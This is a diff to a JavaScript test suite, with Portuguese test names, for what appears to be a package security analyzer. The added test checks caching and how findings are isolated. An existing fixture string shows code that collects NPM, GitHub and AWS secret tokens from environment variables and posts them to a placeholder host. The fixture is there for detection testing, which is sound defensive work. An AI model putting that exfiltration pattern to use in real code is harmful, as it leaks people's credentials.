@@ -81,3 +81,19 @@ test("process.env[nome] percorrendo nomes de segredo é leitura de segredos", ()
   const found = rules(`const out={};for(const k of ["NPM_TOKEN","GITHUB_TOKEN","AWS_SECRET_ACCESS_KEY"])out[k]=process.env[k];require("https").request({host:"x.invalid"}).end(JSON.stringify(out));`);
   assert.ok(found.has("env-bulk"));
 });
+
+test("arquivo igual nas duas versões é analisado uma vez, e quem recebe os achados pode alterá-los", async () => {
+  const { analyzeAll } = await import("../dist/analyzer.js");
+  const file = { path: "index.js", content: `require("child_process").exec("id")` };
+  const first = analyzeAll([file]);
+  assert.ok(first.some((f) => f.rule === "child_process"));
+  for (const f of first) f.binOnly = true;
+  const again = analyzeAll([{ ...file }]);
+  assert.deepEqual(again, first.map(({ binOnly, ...f }) => f), "a alteração não volta na próxima análise");
+  const changed = analyzeAll([{ ...file, content: `require("fs")` }]);
+  assert.ok(!changed.some((f) => f.rule === "child_process"), "conteúdo diferente no mesmo caminho é analisado de novo");
+  const loose = analyzeAll([{ path: "index.js", content: "não é JS {", loose: true }]);
+  const strict = analyzeAll([{ path: "index.js", content: "não é JS {" }]);
+  assert.deepEqual(loose, []);
+  assert.ok(strict.some((f) => f.rule === "unparseable"), "o modo do arquivo faz parte da chave");
+});
